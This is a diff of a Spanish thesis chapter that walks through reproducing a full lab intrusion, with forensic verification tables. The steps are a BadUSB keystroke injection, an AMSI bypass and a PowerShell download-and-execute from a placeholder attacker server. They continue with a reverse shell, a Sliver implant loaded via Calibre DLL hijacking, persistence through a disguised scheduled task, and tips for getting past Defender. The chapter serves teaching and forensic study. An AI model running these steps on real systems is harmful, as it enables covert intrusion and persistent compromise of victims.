@@ -1,98 +1,326 @@
 \chapter{Reproducción de la Cadena de Ataque}
 \label{chap:reproduccion}
 
-% TODO [Capítulo nuevo] - Redactar la introducción.
-% Idea general: el objetivo de este capítulo es que el lector pueda reconstruir la
-% intrusión completa en un entorno de laboratorio a partir de los repositorios de
-% GitHub de apoyo. A diferencia de los capítulos anteriores (que explican QUÉ pasó
-% y CÓMO se construyó cada pieza), este capítulo es una ruta práctica: qué
-% descargar, cómo compilarlo, dónde deja la shell, cómo preparar el BadUSB, cómo
-% secuestrar la DLL para cargar el implante de Sliver y cómo comprobar que la kill
-% chain ha funcionado.
-%
-% Nota de uso responsable a incluir aquí (o en la Sección~1): material de estudio
-% para uso EXCLUSIVO en laboratorio controlado y desechable; la PoC es no
-% destructiva y los valores específicos aparecen saneados.
+Los capítulos anteriores responden a dos preguntas complementarias: \emph{qué} ocurrió durante el incidente y dónde quedaron sus rastros (Capítulo~\ref{chap:incidente}), y \emph{cómo} y \emph{por qué} se construyó cada pieza ofensiva (Capítulo~\ref{chap:red-team}). Este capítulo responde a una tercera pregunta: \emph{cómo se ejecuta}. Su objetivo es que el lector pueda reconstruir la intrusión completa en un entorno de laboratorio propio, de principio a fin, a partir de los repositorios públicos del trabajo.
+
+La guía es una ruta práctica y lineal: qué repositorios descargar, cómo compilar cada componente, dónde deja la \textit{shell} el primer \textit{stage}, cómo se prepara el dispositivo \textit{BadUSB}, cómo se secuestra la \acrshort{dll} de Calibre para cargar el implante de Sliver y cómo se comprueba que la \textit{kill chain} se ha completado. Cada fase remite al código ya explicado en el Capítulo~\ref{chap:red-team}, que se toma aquí como referencia conceptual: este capítulo no repite la teoría, solo el procedimiento.
+
+\medskip
+\noindent\textbf{Nota de uso responsable.} Todo el material descrito en este capítulo es material de estudio para uso \textbf{exclusivo en un entorno de laboratorio controlado, aislado y desechable}. La PoC de impacto final es no destructiva y los valores específicos de la operación real (direcciones IP, puertos, nombres de instancias) aparecen saneados mediante marcadores de posición como \texttt{<IP\_ATACANTE>} o \texttt{<PUERTO\_RS>}, que el lector debe sustituir por los de su propio laboratorio.
 
 % =============================================================================
 
 \section{Repositorios de apoyo del trabajo}
 \label{sec:repositorios}
 
-% TODO [REPOS - CRÍTICO] - Destacar y resaltar los repositorios de GitHub.
-% Aquí es donde los repos deben quedar MUY claros y separados como material de
-% valor didáctico. Cada uno debe tener: nombre, URL, propósito y qué permite
-% "jugar" al lector (la carga didáctica). Recomendado: una tabla (columnas
-% Repo / URL / Propósito / Valor didáctico) o un recuadro destacado.
-%
-% Pendiente de confirmar la lista REAL de repos con su URL:
-%   - mal-dev-lab (nyascla) ... [rellenar]
-%   - repo BadUSB / payload ... [rellenar]
-%   - repo DLL hijacking / implante Sliver ... [rellenar]
-%   - otros respositorios de apoyo ... [rellenar]
-%
-% Nota: revisar que todas las citas de extras/references.bib apuntan a la rama /
-% estructura CANÓNICA (hay rutas legacy duplicadas; unificar). Ver también
-% inconsistencia netutils.dll vs calibre-launcher.dll en results.tex.
+El código ofensivo del escenario se publica en GitHub como material didáctico abierto. Dos repositorios contienen las herramientas que materializan los dos \textit{stages} del ataque, y un tercer repositorio de apoyo recoge las PoC auxiliares utilizadas en la operación:
+
+\begin{table}[H]
+    \centering
+    \caption{Repositorios de GitHub del trabajo y su valor didáctico}
+    \label{tab:repositorios}
+    \renewcommand{\arraystretch}{1.4}
+    \small
+    \begin{tabularx}{\textwidth}{|K{3.4cm}|L|L|}
+        \hline
+        \multicolumn{3}{|c|}{\cellcolor{blue!15}\bfseries Repositorios públicos de la cadena de ataque} \\ \hline
+        \textbf{Repositorio} & \textbf{Propósito} & \textbf{Qué permite ``jugar'' al lector} \\ \hline
+        \textbf{shellcode-toolkit} \newline \url{https://github.com/nyascla/shellcode-toolkit} \cite{shellcode-toolkit} &
+        Framework didáctico para crear \textit{shellcodes} Windows (x86/x64) con NASM: plantillas \acrshort{pic}, \textit{runtime linking} vía \acrshort{peb}, \textit{hashing} ROL/XOR y sistema de build automatizado. Contiene la \textit{reverse shell} real del Stage~1. &
+        Compilar la \textit{reverse shell} del ataque con un comando, modificarla (IP, puerto, APIs) y crear \textit{shellcodes} propios desde la plantilla, con documentación teórica paso a paso. \\ \hline
+        \textbf{dll-hijack-toolkit} \newline \url{https://github.com/nyascla/dll-hijack-toolkit} \cite{dll-hijack-toolkit} &
+        Toolkit que convierte cualquier \acrshort{dll} legítima vulnerable en una \acrshort{dll} \textit{proxy/stager}: genera el fichero \texttt{.def} con \textit{forwarders} y compila el \textit{stager} que descarga y carga reflectivamente el implante. Incluye laboratorios progresivos de la técnica y del formato \acrshort{pe}. &
+        Regenerar el Stage~2 completo con un comando sobre cualquier aplicación del catálogo HijackLibs, y estudiar la técnica por capas: \textit{baseline}, \textit{proxying} e integración con el \textit{stager}. \\ \hline
+        \textbf{All-Things-Cybersecurity} \newline \url{https://github.com/nyascla/All-Things-Cybersecurity} &
+        Repositorio de apoyo con PoCs didácticas de \acrshort{ttp}s ofensivas. De aquí salen los componentes auxiliares de la operación: el \textit{script} del dispositivo \textit{BadUSB} \cite{badusb-payload}, los \textit{bypasses} de \acrshort{amsi} \cite{amsi-bypass-patching, amsi-bypass-reflection} y el \textit{assembly} .NET de la fase final \cite{atc-dotnet-createfile}. &
+        Experimentar con cada técnica de forma aislada: emulación \acrshort{hid}, evasión de \acrshort{amsi}, \textit{syscalls} y ejecución de \textit{assemblies} .NET. \\ \hline
+    \end{tabularx}
+\end{table}
+
+Los dos primeros repositorios son \textbf{autocontenidos}: cada uno incluye su propio sistema de build (\texttt{tools/build.py} y \texttt{build.py} respectivamente) y documentación técnica en sus carpetas \texttt{docs/}, por lo que no requieren conocimiento previo del resto del trabajo para ser utilizados.
 
 % =============================================================================
 
 \section{Requisitos y entorno de laboratorio}
 \label{sec:requisitos-reproduccion}
 
-% TODO [Requirementos] Redactar: hardware (BadUSB/Flipper/Rubber Ducky), máquina
-% víctima Windows 11 unida a dominio (GOAD-Light), servidores AWS (CDN, reverse
-% shell, Sliver), herramientas y versiones, topología de red, tiempos estimados
-% por fase.
+\subsection*{Topología}
+
+La reproducción emplea la misma topología descrita en la metodología (Figura~\ref{fig:ataque}): una estación de trabajo víctima y de uno a tres servidores del atacante. En el escenario original los servidores se desplegaron en AWS; para el laboratorio basta una única máquina atacante (p.\,ej. Kali Linux) que acumule los tres roles:
+
+\begin{itemize}
+    \item \textbf{Máquina víctima:} Windows~11 actualizado, unida al dominio \textbf{GOAD-Light} \cite{goad-light}, con Windows Defender, SmartScreen y \acrshort{amsi} habilitados. Incorpora \textbf{Sysmon} para telemetría del \textit{endpoint} y \textbf{Suricata} para monitorización de red.
+    \item \textbf{Máquina(s) atacante:} aloja el \acrshort{cdn} que sirve los \textit{payloads} por HTTP, el \textit{listener} de la \textit{reverse shell} y el servidor \acrshort{c2} de Sliver. Pueden ser tres instancias separadas (arquitectura original) o una sola máquina con tres puertos distintos.
+\end{itemize}
+
+\subsection*{Hardware}
+
+\begin{itemize}
+    \item \textbf{Dispositivo \textit{BadUSB}}: Flipper Zero, USB Rubber Ducky o cualquier dispositivo programable capaz de emular un teclado \acrshort{hid}. En la operación original se empleó un Flipper Zero \cite{badusb-payload}.
+\end{itemize}
+
+\subsection*{Software del lado atacante}
+
+\begin{itemize}
+    \item Build del Stage~1: \textbf{NASM} y \textbf{uv} \cite{shellcode-toolkit}.
+    \item Build del Stage~2: \textbf{clang + lld}, \textbf{make} (o \texttt{mingw32-make} en Windows), \textbf{uv} con \texttt{pefile} \cite{dll-hijack-toolkit}.
+    \item \textbf{Sliver} como \textit{framework} \acrshort{c2} (servidor y consola).
+    \item Aplicación legítima \textbf{Calibre} instalada en la víctima: la \acrshort{dll} objetivo (\texttt{calibre-launcher.dll}) se extrae de su directorio de instalación. La entrada de \textit{HijackLibs} confirma su susceptibilidad al secuestro \cite{hijacklibs-calibre-launcher}.
+\end{itemize}
+
+\subsection*{Software del lado analista (verificación)}
+
+KAPE para la triaje de artefactos, Volatility~3 para el volcado de memoria, EvtxECmd/PECmd para registros y Prefetch, y Wireshark/Suricata para las capturas de red (véase la Sección~\ref{sec:verificacion-reproduccion}).
+
+\subsection*{Tiempos estimados}
+
+Con el entorno ya desplegado, los tiempos orientativos por fase son: \textbf{Fase 1} $\approx$ 30\,min (el grueso es la compilación y prueba del \textit{shellcode}), \textbf{Fase 2} $\approx$ 45--60\,min (instalación de Sliver incluida), \textbf{Fase 3} $\approx$ 15\,min.
+
+% =============================================================================
 
 \section{Mapa de la reproducción}
 \label{sec:mapa-reproduccion}
 
-% TODO [Tabla maestra] Redactar la tabla que cruza: Paso | Repo/archivo | Comando
-% clave | Resultado esperado | Artefacto/EventID que lo confirma. Sirve de
-% "mapa" del capítulo y como puente hands-on <-> forense.
+La Tabla~\ref{tab:tabla-maestra} cruza cada paso del procedimiento con el repositorio y fichero que lo materializa, el comando clave, el resultado esperado y la evidencia que lo confirma en la víctima. Sirve de mapa del capítulo y como puente directo entre la ejecución \textit{hands-on} y el análisis forense posterior.
 
-% =============================================================================
-% Esta guía se organiza en tres fases que reflejan las dos etapas del ataque
-% (Stage 1 y Stage 2) más la verificación final del impacto. Cada fase remite al
-% código ya explicado en el Capítulo~\ref{chap:red-team}.
+\begin{table}[H]
+    \centering
+    \caption{Tabla maestra de la reproducción: paso $\rightarrow$ repositorio/archivo $\rightarrow$ comando $\rightarrow$ resultado $\rightarrow$ evidencia}
+    \label{tab:tabla-maestra}
+    \renewcommand{\arraystretch}{1.35}
+    \footnotesize
+    \begin{tabularx}{\textwidth}{|p{2.5cm}|p{2.9cm}|L|p{2.6cm}|p{2.4cm}|}
+        \hline
+        \multicolumn{5}{|c|}{\cellcolor{blue!15}\bfseries Mapa paso $\rightarrow$ repo $\rightarrow$ comando $\rightarrow$ resultado $\rightarrow$ evidencia} \\ \hline
+        \textbf{Paso} & \textbf{Repo / archivo} & \textbf{Comando clave} & \textbf{Resultado esperado} & \textbf{Evidencia en víctima} \\ \hline
+        F1.1 Build \textit{reverse shell} & shellcode-toolkit \texttt{shellcodes/} \texttt{reverse\_shell} & \texttt{uv run tools/build.py reverse\_shell} & \texttt{build/x86/ reverse\_shell.exe} & --- (artefacto ofensivo) \\ \hline
+        F1.1 \textit{Listener} & shellcode-toolkit \texttt{tools/} \texttt{reverse\_shell/} \texttt{mini\_c2.py} & \texttt{uv run python tools/reverse\_shell/mini\_c2.py} & \textit{listener} en \texttt{<PUERTO\_RS>} & --- \\ \hline
+        F1.2 \textit{Payload} BadUSB & ATC \texttt{bad-usb/} \texttt{reverse-shell-disk} & (cargar el \textit{script} en el dispositivo \acrshort{hid}) & PowerShell lanzado en la víctima & Sysmon EID~1; PowerShell EID~4104 \\ \hline
+        F1.3 Descarga y ejecución & ATC \texttt{download.ps1} & \texttt{Start-Process -WindowStyle Hidden} & PE del \textit{shellcode} en \texttt{\$env:TEMP} & \$MFT; Sysmon EID~11/1 \\ \hline
+        F1.3 \textit{Reverse shell} & --- & (conexión TCP saliente) & \textit{shell} interactiva en el atacante & Sysmon EID~3; captura de red \\ \hline
+        F2.1 Implante Sliver & consola Sliver & \texttt{generate --format shellcode --http ...} & \texttt{<IMPLANTE>.bin} & --- (artefacto ofensivo) \\ \hline
+        F2.1 \acrshort{cdn} de entrega & dll-hijack-toolkit \texttt{tools/} \texttt{http-server.py} & \texttt{python tools/http-server.py --port <PUERTO\_HTTP>} & \textit{shellcode} servido por HTTP & Capturas Suricata \\ \hline
+        F2.2 \acrshort{dll} proxy/stager & dll-hijack-toolkit \texttt{build.py} + \texttt{stager/} & \texttt{uv run --with pefile python build.py ...} & \texttt{build/} \texttt{calibre-launcher.dll} \texttt{+ .def} & --- (artefacto ofensivo) \\ \hline
+        F2.3 Despliegue del \textit{hijack} & --- & \texttt{robocopy} + \texttt{ren} + \texttt{copy} & \acrshort{dll} maliciosa junto a \texttt{calibre-debug.exe} & \$MFT; Sysmon EID~11 \\ \hline
+        F2.3 Persistencia & --- & \texttt{schtasks /create /tn "CalibreUpdater"} & Tarea programada diaria & TaskScheduler EID~106/200/201 \\ \hline
+        F2.3 Carga reflectiva + \textit{beacon} & --- & (ejecutar \texttt{calibre-debug.exe}) & \textit{beacon} en la consola Sliver & Sysmon EID~7/3; volcado RAM \\ \hline
+        F3 \textit{Assembly} .NET & ATC \texttt{dot-NET/} \texttt{CreateFile} & \texttt{execute-assembly} (Sliver) & \texttt{desktop\_proof.txt} en el escritorio & Sysmon EID~11/7; \$MFT/USN \\ \hline
+    \end{tabularx}
+\end{table}
+
 % =============================================================================
 
 \section{Fase 1 --- Obtención de la reverse shell}
 \label{sec:reproduccion-fase1}
 
-% TODO [Fase 1] Redactar, subdividiendo:
-%   1.1 Descarga y compilación del payload (comandos de build, dónde deja la shell).
-%   1.2 Preparación del dispositivo BadUSB (script/emulación HID).
-%   1.3 Conexión, listener y captura de la shell (comando + evidencia).
+Esta fase reproduce el Stage~1 completo: compilación del \textit{payload}, entrega física mediante \textit{BadUSB} y captura de la sesión remota (véanse las Secciones~\ref{sec:bad-usb} y~\ref{sec:shellcodes} para el diseño interno de cada pieza).
+
+\subsection{Descarga y compilación del \textit{payload}}
+\label{sec:rep-f1-build}
+
+En la máquina atacante:
+
+\begin{verbatim}
+git clone https://github.com/nyascla/shellcode-toolkit.git
+cd shellcode-toolkit
+winget install NASM.NASM          # (o apt install nasm en Linux)
+winget install --id=astral-sh.uv  # gestor del entorno Python
+\end{verbatim}
+
+Antes de compilar, se edita la constante \texttt{IP\_LOCAL} en el código fuente de la \textit{reverse shell} (\texttt{shellcodes/reverse\_shell/main\_x86.asm}, línea $\approx$271) para que apunte a la máquina atacante \texttt{<IP\_ATACANTE>} y al puerto \texttt{<PUERTO\_RS>} del \textit{listener}. A continuación:
+
+\begin{verbatim}
+uv run tools/build.py reverse_shell          # x86 (payload del ataque)
+uv run tools/build.py reverse_shell --arch x64   # variante x64 opcional
+\end{verbatim}
+
+El build genera dos salidas en \texttt{build/<arch>/}: el \textit{shellcode} plano (\texttt{.bin}) y el mismo código envuelto en un \acrshort{pe} mínimo (\texttt{.exe}), equivalente al \textit{wrapper} empleado en la operación para que el \textit{payload} deje rastro deliberado en disco y su análisis posterior resulte más cómodo (Sección~\ref{sec:shellcodes}). Es este \texttt{reverse\_shell.exe} el que se sirve a la víctima.
+
+Finalmente, se publica el ejecutable por HTTP con el nombre de camuflaje usado en la operación (\texttt{config\_vmware.tmp}), por ejemplo copiándolo al directorio servido por el \acrshort{cdn} de la Fase~2 o con cualquier servidor HTTP estático.
+
+\subsection{Preparación del dispositivo \textit{BadUSB}}
+\label{sec:rep-f1-badusb}
+
+El \textit{script} de emulación \acrshort{hid} (formato DuckyScript) está disponible en el repositorio de apoyo \cite{badusb-payload}. Existen dos variantes equivalentes (\texttt{shell\_vmware.txt} y \texttt{shell\_vbox.txt}) según el hipervisor del laboratorio. Su secuencia de teclas inyectadas es:
+
+\begin{enumerate}
+    \item \texttt{Win + R} $\rightarrow$ diálogo de ejecución $\rightarrow$ \texttt{powershell} + \texttt{ENTER}.
+    \item \textit{Bypass} de \acrshort{amsi} en la sesión: en la operación se empleó el método por reflexión (variable estática \texttt{amsiInitFailed = \$true} de la clase \texttt{AmsiUtils}), reservando el parcheo directo de \texttt{AmsiScanBuffer} como alternativa \cite{amsi-bypass-reflection, amsi-bypass-patching}.
+    \item Descarga y ejecución del \textit{payload} (\texttt{download.ps1} \cite{badusb-payload}):
+\end{enumerate}
+
+\begin{verbatim}
+$url = "http://<IP_CDN>:<PUERTO_HTTP>/config_vmware.tmp"
+$tmp = "$env:TEMP\<GUID>.tmp"; $exe = "$env:TEMP\<GUID>.exe"
+Invoke-WebRequest -Uri $url -OutFile $tmp -UseBasicParsing
+Move-Item $tmp $exe -Force
+Start-Process $exe -WindowStyle Hidden
+Move-Item $exe $tmp -Force
+\end{verbatim}
+
+El \textit{script} se escribe en la tarjeta SD del dispositivo (o se compila en el firmware, según el modelo) y el dispositivo queda listo para conectarse a la víctima. El doble renombrado \texttt{.tmp}$\rightarrow$\texttt{.exe}$\rightarrow$\texttt{.tmp} mimetiza el binario con los ficheros temporales del sistema una vez ejecutado.
+
+\subsection{Conexión, \textit{listener} y captura de la \textit{shell}}
+\label{sec:rep-f1-listener}
+
+Antes de conectar el dispositivo, se deja escuchando el \textit{listener} en la máquina atacante:
+
+\begin{verbatim}
+uv run python tools/reverse_shell/mini_c2.py   # escucha en 0.0.0.0:<PUERTO_RS>
+# alternativa genérica: nc -lvnp <PUERTO_RS>
+\end{verbatim}
+
+Al conectar el \textit{BadUSB} a la víctima, la secuencia completa se ejecuta en segundos. La captura de la \textit{shell} se confirma con el \textit{prompt} remoto y un reconocimiento básico (\texttt{whoami}, \texttt{systeminfo}, \texttt{ipconfig}). La evidencia del paso queda en: Sysmon EID~1 (proceso \texttt{powershell.exe} hijo de \texttt{explorer.exe}), PowerShell EID~4104 (contenido íntegro del \textit{script}, incluidos el \textit{bypass} y la URL) y Sysmon EID~3 (conexión TCP saliente hacia \texttt{<IP\_ATACANTE>:<PUERTO\_RS>}).
+
+% =============================================================================
 
 \section{Fase 2 --- Secuestro de DLL y despliegue del implante Sliver}
 \label{sec:reproduccion-fase2}
 
-% TODO [Fase 2] Redactar, subdividiendo:
-%   2.1 Generación del implante Sliver y subida al CDN (beacon HTTPS).
-%   2.2 Construcción de la DLL maliciosa (Side Loading + Proxying, fichero .def,
-%       compilación con mingw).
-%   2.3 Inyección y carga reflectiva del implante (paso a paso + evidencia).
+Esta fase reproduce el Stage~2: desde la \textit{reverse shell} de la fase anterior se despliega el implante persistente de Sliver mediante \textit{\acrshort{dll} Hijacking} weaponizado (véanse las Secciones~\ref{sec:weaponizacion-dll}, \ref{sec:persistencia} y \ref{sec:c2}).
+
+\subsection{Generación del implante Sliver y subida al \acrshort{cdn}}
+\label{sec:rep-f2-sliver}
+
+En el servidor \acrshort{c2} se instala Sliver y se genera el implante en formato \textit{shellcode} (necesario para la carga reflectiva del apartado siguiente):
+
+\begin{verbatim}
+curl https://sliver.sh/install | sudo bash
+sliver
+sliver > generate --os windows --arch amd64 --format shellcode \
+         --http <IP_C2>:<PUERTO_C2> --save ./<IMPLANTE>.bin
+sliver > https --lport <PUERTO_C2>     # listener del beacon
+\end{verbatim}
+
+El \textit{shellcode} resultante se sirve por HTTP desde el servidor \acrshort{cdn} con la utilidad incluida en el propio toolkit:
+
+\begin{verbatim}
+python tools/http-server.py --port <PUERTO_HTTP> /ruta/al/dir
+# el shellcode queda accesible en http://<IP_CDN>:<PUERTO_HTTP>/<IMPLANTE>.bin
+\end{verbatim}
+
+\subsection{Construcción de la \acrshort{dll} maliciosa (Side Loading + Proxying)}
+\label{sec:rep-f2-build}
+
+Se localiza la \acrshort{dll} legítima \texttt{calibre-launcher.dll} en el directorio de instalación de Calibre (\texttt{C:\textbackslash Program Files\textbackslash Calibre2}) y se copia a la carpeta \texttt{input/} del toolkit. El build es un único comando:
+
+\begin{verbatim}
+git clone https://github.com/nyascla/dll-hijack-toolkit.git
+cd dll-hijack-toolkit
+copy C:\Program Files\Calibre2\calibre-launcher.dll input\
+uv run --with pefile python build.py --lhost <IP_CDN> --lport <PUERTO_HTTP> \
+    --payload-path /<IMPLANTE>.bin
+\end{verbatim}
+
+\texttt{build.py} \cite{exports_py} automatiza los dos pasos manuales descritos en la Sección~\ref{sec:weaponizacion-dll}: primero genera el fichero \texttt{.def} con un \textit{forwarder} por cada exportación de la \acrshort{dll} real hacia \texttt{calibre-launcher-old.dll} (\acrshort{dll} proxying) y después compila \texttt{stager/stager.c} con clang/lld. El stager resultante descarga el \textit{shellcode} del \acrshort{cdn} al se cargado y lo ejecuta en memoria mediante carga reflectiva, sin escribirlo en disco. Salida:
+
+\begin{verbatim}
+build/
+    calibre-launcher.dll    # <- DLL hijack (proxy + stager)
+    calibre-launcher.def    # forwarders a calibre-launcher-old.dll
+\end{verbatim}
+
+Antes del despliegue conviene validar la cadena en local con los laboratorios del propio repositorio (\texttt{labs/hijack/00-base} $\rightarrow$ \texttt{01-proxying} $\rightarrow$ \texttt{02-integration}) y con el \texttt{test-harness.exe} compilable desde \texttt{stager/Makefile} \cite{dll-hijack-toolkit}.
+
+\subsection{Inyección y carga reflectiva del implante}
+\label{sec:rep-f2-despliegue}
+
+Desde la \textit{reverse shell} activa en la víctima:
+
+\begin{enumerate}
+    \item \textbf{Side Loading.} Se copia la aplicación legítima a una ruta escribible por el usuario:
+    \begin{verbatim}
+robocopy "C:\Program Files\Calibre2" ^
+    "%LOCALAPPDATA%\Microsoft\WindowsApps\Calibre2" ^
+    /E /COPY:DAT /R:3 /W:5
+    \end{verbatim}
+    \item \textbf{Transferencia.} Se descarga \texttt{build/calibre-launcher.dll} desde el \acrshort{cdn} al directorio copiado.
+    \item \textbf{Secuestro.} Se renombra la \acrshort{dll} legítima y se planta la maliciosa con su nombre:
+    \begin{verbatim}
+ren calibre-launcher.dll calibre-launcher-old.dll
+move calibre-launcher_hijack.dll calibre-launcher.dll
+    \end{verbatim}
+    \item \textbf{Persistencia.} Se crea la tarea programada camuflada como actualizador \cite{dll-hijack-toolkit}:
+    \begin{verbatim}
+schtasks /create /tn "CalibreUpdater" ^
+  /tr "%LOCALAPPDATA%\Microsoft\WindowsApps\Calibre2\calibre-debug.exe ^
+       -c \"import time; time.sleep(86400)\"" ^
+  /sc daily /st 09:00
+    \end{verbatim}
+    \item \textbf{Activación.} Al ejecutarse \texttt{calibre-debug.exe} (manualmente ahora, o por la tarea en cada inicio), el cargador de Windows resuelve \texttt{calibre-launcher.dll} desde el directorio del ejecutable: carga nuestra \acrshort{dll}, que reenvía todas las funciones a \texttt{calibre-launcher-old.dll} (la aplicación sigue funcionando sin síntomas) y, en paralelo, descarga el \textit{shellcode} del \acrshort{cdn} y lo carga reflectivamente en memoria.
+\end{enumerate}
+
+La activación se confirma en la consola de Sliver con el registro del nuevo \textit{beacon} (\texttt{sliver > beacons}). En la víctima, la evidencia queda en Sysmon EID~7 (carga de \texttt{calibre-launcher.dll} en el proceso de Calibre), Sysmon EID~3 (conexiones periódicas hacia \texttt{<IP\_C2>}) y, en el volcado de memoria, las regiones ejecutables sin respaldo en disco (\textit{unbacked memory}) del implante.
+
+% =============================================================================
 
 \section{Fase 3 --- Acciones finales: prueba de éxito}
 \label{sec:reproduccion-fase3}
 
-% TODO [Fase 3] Redactar: ejecución del assembly .NET desde el implante, creación
-% del fichero indicador en el escritorio y cómo verificar que la kill chain se ha
-% completado (IOC de cierre).
+Con el \textit{beacon} activo, se ejecuta la acción final de la \textit{kill chain}: un \textit{assembly} .NET de post-explotación que demuestra la capacidad operativa sin daño real (véase la Sección~\ref{sec:acciones-finales}).
+
+\begin{enumerate}
+    \item Se compila en el atacante la PoC del \textit{assembly} (proyecto \texttt{CreateFile} del repositorio de apoyo \cite{atc-dotnet-createfile}), adaptada para generar el fichero \texttt{desktop\_proof.txt} en el escritorio del usuario como indicador de compromiso controlado.
+    \item Desde la consola Sliver se selecciona el \textit{beacon} y se ejecuta el \textit{assembly} en memoria dentro del propio proceso anfitrión:
+    \begin{verbatim}
+sliver > beacons
+sliver > use <ID_BEACON>
+sliver (BEACON) > execute-assembly /ruta/al/CreateFile.exe
+    \end{verbatim}
+    \item El implante carga el \acrshort{clr} dentro del proceso de Calibre, ejecuta el código gestionado y deposita el fichero indicador. La \textit{kill chain} queda completada.
+\end{enumerate}
+
+\textbf{IOC de cierre:} la presencia de \texttt{desktop\_proof.txt} en el escritorio demuestra la cadena completa ---acceso físico $\rightarrow$ \textit{reverse shell} $\rightarrow$ implante \acrshort{c2} en memoria $\rightarrow$ ejecución arbitraria---. La evidencia forense del paso: Sysmon EID~11 (creación del fichero), Sysmon EID~7 (carga de las bibliotecas del \acrshort{clr} en un proceso no nativo .NET) y las marcas del \$MFT/USN Journal sobre el escritorio del usuario.
+
+% =============================================================================
 
 \section{Verificación y trazabilidad}
 \label{sec:verificacion-reproduccion}
 
-% TODO [Verificación] Redactar: cómo comprobar en cada paso que la fase quedó
-% registrada. Tabla: Paso | Técnica MITRE ATT&CK | EventID/artefacto | Herramienta
-% forense (KAPE, Volatility 3, EvtxECmd, Wireshark).
+Cada paso de la reproducción deja un rastro comprobable. La Tabla~\ref{tab:verificacion} resume cómo verificar, paso a paso, que cada fase quedó registrada, con la técnica MITRE ATT\&CK ejecutada, el artefacto o evento que la confirma y la herramienta forense empleada para observarlo.
+
+\begin{table}[H]
+    \centering
+    \caption{Verificación paso a paso: técnica, artefacto/evento y herramienta de comprobación}
+    \label{tab:verificacion}
+    \renewcommand{\arraystretch}{1.35}
+    \small
+    \begin{tabularx}{\textwidth}{|p{3.1cm}|p{3.5cm}|L|p{3.1cm}|}
+        \hline
+        \multicolumn{4}{|c|}{\cellcolor{blue!15}\bfseries Trazabilidad de la reproducción} \\ \hline
+        \textbf{Paso} & \textbf{Técnica MITRE ATT\&CK} & \textbf{EventID / artefacto} & \textbf{Herramienta} \\ \hline
+        Conexión del \textit{BadUSB} & Replication Through Removable Media (T1091); Input Injection (T1674) & Event Log \texttt{System} y \texttt{DriverFrameworks-UserMode} (enumeración USB); Sysmon EID~1 (\texttt{powershell.exe} hijo de \texttt{explorer.exe}) & EvtxECmd \\ \hline
+        \textit{Bypass} de \acrshort{amsi} y \textit{script} inicial & PowerShell (T1059.001) & PowerShell \textit{Operational} EID~4104 (\textit{script} íntegro, aunque estuviera ofuscado) & EvtxECmd \\ \hline
+        Descarga del \textit{payload} en \texttt{\$env:TEMP} & Ingress Tool Transfer (T1105) & Marcas MACB del \$MFT; Sysmon EID~11/1 & KAPE + MFTECmd; EvtxECmd \\ \hline
+        \textit{Reverse shell} & Remote Services (T1021) & Sysmon EID~3 (TCP saliente a \texttt{<IP\_ATACANTE>}); conexión en la captura & Wireshark / Suricata \\ \hline
+        Copia de Calibre y plantado de la \acrshort{dll} & DLL Search Order Hijacking (T1574.001); Masquerading (T1036.005) & \$MFT (copia, creación y renombrado); Sysmon EID~11 & KAPE + MFTECmd; EvtxECmd \\ \hline
+        Tarea programada \texttt{CalibreUpdater} & Scheduled Task/Job (T1053) & TaskScheduler \textit{Operational} EID~106 (registro) y 200/201 (ejecución) & EvtxECmd \\ \hline
+        Carga reflectiva y \textit{beacon} \acrshort{c2} & Reflective Code Loading (T1620); Web Protocols (T1071.001); Encrypted Channel (T1573) & Sysmon EID~7 + EID~3 con patrón de \textit{beaconing}; regiones RWX \textit{unbacked} en el volcado de RAM; alertas JA3/certificados en Suricata & Volatility~3 (\texttt{malfind}); Wireshark / Suricata \\ \hline
+        \textit{Assembly} .NET y fichero indicador & Data Manipulation (T1565) & Sysmon EID~11 (\texttt{desktop\_proof.txt}); Sysmon EID~7 (carga del \acrshort{clr}); \$MFT/USN Journal & EvtxECmd; Volatility~3 \\ \hline
+    \end{tabularx}
+\end{table}
+
+Una comprobación rápida de fin de ejercicio: la \textit{kill chain} se considera completada si coexisten el fichero \texttt{desktop\_proof.txt} en el escritorio, la tarea \texttt{CalibreUpdater} registrada y el patrón de \textit{beaconing} hacia \texttt{<IP\_C2>} en las capturas de red.
+
+% =============================================================================
 
 \section{Solución de problemas}
 \label{sec:troubleshooting}
 
-% TODO [Troubleshooting] Redactar fallos habituales y su resolución:
-% AMSI detecta el bypass, ruta de la DLL (%LOCALAPPDATA%), Defender bloquea,
-% firewall, desalineación de pila en x64, tiempos de beacon, renombrado de la DLL.
+Fallos habituales durante la reproducción y su resolución:
 
+\begin{itemize}
+    \item \textbf{\acrshort{amsi} detecta el \textit{bypass} o el \textit{script} se cierra al instante.} El parcheo directo de \texttt{AmsiScanBuffer} está firmado por Defender en versiones recientes. Se usa la variante por reflexión (\texttt{amsiInitFailed}) \cite{amsi-bypass-reflection}, siempre en una sesión de PowerShell nueva; para confirmar que el \textit{bypass} está activo basta intentar imprimir una cadena canaria tipo \texttt{amsiutils}: si AMSI no bloquea, el parche funcionó.
+
+    \item \textbf{La aplicación no carga la \acrshort{dll} maliciosa.} La regla de oro del \textit{side loading}: la \acrshort{dll} debe residir en \emph{el mismo directorio} que el ejecutable que la importa. En \texttt{Program Files} no hay permisos de escritura, de ahí el \texttt{robocopy} a \texttt{\%LOCALAPPDATA\%}. Comprobar además que el ejecutable lanzado es el de la carpeta copiada, no el original.
+
+    \item \textbf{La aplicación arranca rota o no arranca tras el \textit{hijack}.} Falta el renombrado: la \acrshort{dll} legítima debe llamarse exactamente \texttt{calibre-launcher-old.dll}, porque los \textit{forwarders} del \texttt{.def} apuntan a ese nombre. Si el nombre no coincide, el \textit{proxying} falla y la aplicación se rompe, delatando la manipulación.
+
+    \item \textbf{Defender bloquea el ejecutable del Stage~1 en disco.} El \texttt{reverse\_shell.exe} es el eslabón más frágil por diseño (toca disco deliberadamente). Verificar que el \textit{bypass} de \acrshort{amsi} se aplicó \emph{antes} de la descarga y que el \textit{script} no se ejecutó en una consola con políticas reforzadas. El Stage~2, al ser \textit{fileless} (carga reflectiva del implante), no sufre esta limitación.
+
+    \item \textbf{La \textit{shell} o el \textit{beacon} no llegan.} Ambas conexiones son salientes: revisar el \textit{firewall} de salida de la víctima, que el \textit{listener} escuche en \texttt{0.0.0.0} (no en \texttt{127.0.0.1}) y que los marcadores \texttt{<IP\_*>}/\texttt{<PUERTO\_*>} se hayan sustituido en \emph{todos} los puntos: \texttt{IP\_LOCAL} del \textit{shellcode}, \texttt{--lhost/--lport} del \texttt{build.py} y \texttt{--http} del \texttt{generate} de Sliver.
+
